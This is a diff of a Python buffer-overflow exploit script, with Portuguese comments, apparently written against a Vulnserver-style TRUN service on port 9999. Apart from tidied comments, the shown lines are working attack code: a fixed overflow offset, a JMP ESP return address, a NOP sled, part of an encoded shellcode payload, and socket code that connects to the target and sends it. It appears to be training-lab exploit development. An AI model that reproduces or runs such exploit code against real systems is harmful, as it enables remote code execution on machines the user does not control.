@@ -9,12 +9,11 @@ PORT = 9999
 # --- Parâmetros do Exploit ---
 PREFIX = b"TRUN /../"
 OFFSET = 2003
-# Endereço do 'JMP ESP' que você encontrou (0x62501203)
+# Endereço do JMP ESP (0x62501203)
 JMP_ESP = 0x62501203
 NOP_SLED = b"\x90" * 20
 
-# Shellcode (formatado como um único bloco de bytes)
-# Isso é muito mais limpo do que usar 'shellcode += ...'
+# Shellcode 
 SHELLCODE = (
     b"\xda\xc0\xba\xad\xb6\x07\x1c\xd9\x74\x24\xf4"
     b"\x58\x33\xc9\xb1\x52\x31\x50\x17\x83\xe8\xfc"
@@ -64,7 +63,7 @@ try:
 
     # --- Envio do Exploit ---
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-    s.settimeout(5) # Boa prática: adicione um timeout
+    s.settimeout(5)
     
     print(f"[*] Conectando a {HOST}:{PORT}...")
     s.connect((HOST, PORT))
